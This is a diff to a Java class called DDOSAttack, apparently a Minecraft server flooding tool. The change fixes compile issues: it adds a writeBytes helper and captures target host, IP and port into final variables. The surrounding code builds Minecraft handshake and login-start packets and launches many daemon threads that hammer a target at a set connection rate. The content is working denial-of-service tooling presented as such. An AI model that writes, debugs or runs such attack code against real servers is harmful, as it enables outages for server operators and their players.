@@ -721,7 +721,7 @@ class DDOSAttack {
             }
         }
 
-        // ---------- 3. 清屏后尝试 Figlet（可用则 Figlet，不可用则 ASCII 降级） ----------
+        // ---------- 3. 清屏后尝试 Figlet ----------
         clearScreen();
         if (!runFiglet("DDOS-Attack")) {
             System.out.println(" ____  ____   ___  ____          _   _   _             _     ");
@@ -834,12 +834,17 @@ class DDOSAttack {
         return out.toByteArray();
     }
 
+    // 辅助方法：向 ByteArrayOutputStream 写入 byte[]，不抛受检 IOException
+    static void writeBytes(ByteArrayOutputStream out, byte[] data) {
+        out.write(data, 0, data.length);
+    }
+
     static byte[] encodeString(String s) {
         try {
             byte[] data = s.getBytes("UTF-8");
             ByteArrayOutputStream out = new ByteArrayOutputStream();
-            out.write(encodeVarint(data.length));
-            out.write(data);
+            writeBytes(out, encodeVarint(data.length));
+            writeBytes(out, data);
             return out.toByteArray();
         } catch (UnsupportedEncodingException e) {
             throw new RuntimeException(e);
@@ -848,26 +853,26 @@ class DDOSAttack {
 
     static byte[] packMCFrame(byte[] packetData) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
-        out.write(encodeVarint(packetData.length));
-        out.write(packetData);
+        writeBytes(out, encodeVarint(packetData.length));
+        writeBytes(out, packetData);
         return out.toByteArray();
     }
 
     static byte[] createHandshakePacket(String host, int port, int nextState) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
         out.write(0x00);
-        out.write(encodeVarint(MC_PROTOCOL_VERSION));
-        out.write(encodeString(host));
+        writeBytes(out, encodeVarint(MC_PROTOCOL_VERSION));
+        writeBytes(out, encodeString(host));
         out.write((port >> 8) & 0xFF);
         out.write(port & 0xFF);
-        out.write(encodeVarint(nextState));
+        writeBytes(out, encodeVarint(nextState));
         return packMCFrame(out.toByteArray());
     }
 
     static byte[] createLoginStartPacket(String username) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
         out.write(0x00);
-        out.write(encodeString(username));
+        writeBytes(out, encodeString(username));
         return packMCFrame(out.toByteArray());
     }
 
@@ -972,10 +977,15 @@ class DDOSAttack {
             System.out.println("\n[!] 收到中断信号。");
         }));
 
+        // 把 target 的字段捕获到 effectively final 的局部变量，供 lambda 使用
+        final String targetHost = target.host;
+        final String targetIp = target.ip;
+        final int targetPort = target.port;
+
         Thread[] workers = new Thread[threadsCount];
         for (int i = 0; i < threadsCount; i++) {
             workers[i] = new Thread(() ->
-                    mcAttackThread(target.host, target.port, target.ip,
+                    mcAttackThread(targetHost, targetPort, targetIp,
                             connRate, mcStats, stop));
             workers[i].setDaemon(true);
             workers[i].start();
